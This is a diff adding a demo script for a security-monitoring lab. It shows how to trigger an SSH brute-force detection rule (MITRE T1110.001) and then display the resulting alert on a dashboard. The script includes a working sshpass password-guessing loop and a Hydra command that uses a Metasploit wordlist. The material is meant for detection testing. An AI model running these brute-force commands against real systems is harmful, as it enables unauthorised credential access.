@@ -1,0 +1,28 @@
+================================================================================
+ATTACK DEMO: LINUX SSH BRUTE FORCE (CREDENTIAL ACCESS)
+================================================================================
+MITRE Tactic:    Credential Access
+MITRE Technique: T1110.001 (Password Guessing)
+Rule Triggered:  RULE-VM-LINUX (Severity: HIGH)
+Condition:       5+ failed SSH logins from the same source IP within 60 seconds
+
+--------------------------------------------------------------------------------
+HOW TO EXECUTE:
+--------------------------------------------------------------------------------
+Open terminal on Kali Linux or attacking machine, replace <TARGET_IP> with your
+monitored Linux VM IP address, and paste ONE of the following commands:
+
+[METHOD A: Simple 1-Line Bash Loop (No Extra Tools Needed)]
+for i in {1..6}; do
+    sshpass -p "WrongPassword$i" ssh -o StrictHostKeyChecking=no testuser@<TARGET_IP>
+done
+
+[METHOD B: Using Hydra (Real Adversary Tool from Kali Linux)]
+hydra -l testuser -P /usr/share/wordlists/metasploit/unix_passwords.txt ssh://<TARGET_IP> -t 4
+
+--------------------------------------------------------------------------------
+WHAT TO SHOW ON DASHBOARD:
+--------------------------------------------------------------------------------
+1. Look at the MITRE ATT&CK Matrix: The "Credential Access" column will light up with a HIGH badge.
+2. Open "Incident Case Hub": You will see "Linux repeated failed logins" with 5+ raw events.
+3. Show the source IP address and username "testuser" captured automatically.
